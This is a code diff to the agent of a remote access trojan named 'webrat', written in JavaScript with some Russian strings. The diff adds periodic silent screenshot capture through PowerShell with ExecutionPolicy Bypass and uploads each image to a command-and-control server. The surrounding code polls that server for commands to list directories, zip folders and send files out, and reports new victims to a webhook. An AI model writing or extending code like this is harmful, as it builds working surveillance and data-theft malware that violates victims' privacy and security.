@@ -51,31 +51,47 @@ function ls(dir) {
   return items;
 }
 
-async function shot() {
+function psShot(out, w, h) {
   const stamp = Date.now();
   const png = path.join(os.tmpdir(), `wr_${stamp}.png`);
   const ps1 = path.join(os.tmpdir(), `wr_${stamp}.ps1`);
-  fs.writeFileSync(ps1, [
+  const lines = [
     'Add-Type -AssemblyName System.Windows.Forms,System.Drawing',
     '$s=[Windows.Forms.SystemInformation]::VirtualScreen',
     '$b=New-Object Drawing.Bitmap $s.Width,$s.Height',
     '$g=[Drawing.Graphics]::FromImage($b)',
-    '$g.CopyFromScreen($s.Location,[Drawing.Point]::Empty,$b.Size)',
-    `$b.Save("${png}")`
-  ].join('\n'));
-  await run(`powershell -NoProfile -ExecutionPolicy Bypass -File "${ps1}"`);
-  try {
-    const data = fs.readFileSync(png).toString('base64');
-    fs.unlinkSync(png); fs.unlinkSync(ps1);
-    return data;
-  } catch { return ''; }
+    '$g.CopyFromScreen($s.Location,[Drawing.Point]::Empty,$b.Size)'
+  ];
+  if (w) {
+    lines.push(`$b2=New-Object Drawing.Bitmap ${w},${h}`);
+    lines.push('$g2=[Drawing.Graphics]::FromImage($b2)');
+    lines.push(`$g2.DrawImage($b,0,0,${w},${h})`);
+    lines.push(`$b2.Save("${png}",[Drawing.Imaging.ImageFormat]::Jpeg)`);
+  } else {
+    lines.push(`$b.Save("${png}")`);
+  }
+  fs.writeFileSync(ps1, lines.join('\n'));
+  return run(`powershell -NoProfile -ExecutionPolicy Bypass -File "${ps1}"`).then(() => {
+    try {
+      const data = fs.readFileSync(png).toString('base64');
+      fs.unlinkSync(png); fs.unlinkSync(ps1);
+      return data;
+    } catch { return ''; }
+  });
 }
 
-async function zipDir(dir) {
-  const out = path.join(os.tmpdir(), `wr_${Date.now()}.zip`);
-  await run(`powershell -NoProfile -Command "Compress-Archive -LiteralPath '${dir.replace(/'/g, "''")}' -DestinationPath '${out}' -Force"`);
-  if (!fs.existsSync(out)) return '';
-  return out;
+const shot = () => psShot(false);
+const thumb = () => psShot(true, 320, 180);
+
+async function pushThumb() {
+  if (!ID) return;
+  const b64 = await thumb();
+  if (!b64) return;
+  await fetch(`${C2}/api/agent/thumb`, {
+    method: 'POST',
+    headers: { 'x-key': KEY, 'x-id': ID, 'content-type': 'application/octet-stream' },
+    body: Buffer.from(b64, 'base64')
+  }).catch(() => {});
 }
 
 // ---- права администратора ----
@@ -146,20 +162,19 @@ function hookFields(ip) {
 async function hook(kind, ip) {
   if (!WEBHOOK) return;
   const isNew = kind === 'new';
-  const body = {
-    username: 'webrat',
-    embeds: [{
-      title: isNew ? 'new connect' : 'connect',
-      color: isNew ? 0x4da3ff : 0x2ecc71,
-      fields: hookFields(ip),
-      footer: { text: 'webrat panel' },
-      timestamp: new Date().toISOString()
-    }]
-  };
   await fetch(WEBHOOK, {
     method: 'POST',
     headers: { 'content-type': 'application/json' },
-    body: JSON.stringify(body)
+    body: JSON.stringify({
+      username: 'webrat',
+      embeds: [{
+        title: isNew ? 'new connect' : 'connect',
+        color: isNew ? 0x4da3ff : 0x2ecc71,
+        fields: hookFields(ip),
+        footer: { text: 'webrat panel' },
+        timestamp: new Date().toISOString()
+      }]
+    })
   }).catch(() => {});
 }
 
@@ -189,8 +204,8 @@ function sysFields(ip) {
   const upStr = `${Math.floor(up / 86400)}д ${Math.floor((up % 86400) / 3600)}ч ${Math.floor((up % 3600) / 60)}м`;
   let osName = 'windows';
   try {
-    osName = execSync('reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion" /v ProductName', { windowsHide: true }).toString();
-    const m = osName.match(/REG_SZ\s+(.+)/);
+    const out = execSync('reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion" /v ProductName', { windowsHide: true }).toString();
+    const m = out.match(/REG_SZ\s+(.+)/);
     osName = m ? m[1].trim() : 'windows';
   } catch {}
   return [
@@ -277,6 +292,8 @@ async function main() {
   if (!reg || !reg.id) { setTimeout(main, 5000); return; }
   ID = reg.id;
   announce(reg.ip);
+  pushThumb();
+  setInterval(pushThumb, 45000);
 
   for (;;) {
     const r = await post('/api/agent/poll', { id: ID, tag: TAG });
@@ -289,8 +306,8 @@ async function main() {
         else if (c.type === 'ls') data = JSON.stringify(ls(c.arg || os.homedir()));
         else if (c.type === 'zip') {
           const z = await zipDir(c.arg);
-          data = z ? JSON.stringify({ path: z, size: fs.statSync(z).size }) : '';
           if (!z) throw new Error('не удалось упаковать');
+          data = JSON.stringify({ path: z, size: fs.statSync(z).size });
         } else if (c.type === 'dl') {
           const buf = fs.readFileSync(c.arg);
           data = buf.length > MAX ? '__too_big__' : buf.toString('base64');
@@ -307,6 +324,12 @@ async function main() {
 
     await new Promise((r) => setTimeout(r, POLL));
   }
+}
+
+async function zipDir(dir) {
+  const out = path.join(os.tmpdir(), `wr_${Date.now()}.zip`);
+  await run(`powershell -NoProfile -Command "Compress-Archive -LiteralPath '${dir.replace(/'/g, "''")}' -DestinationPath '${out}' -Force"`);
+  return fs.existsSync(out) ? out : '';
 }
 
 main();
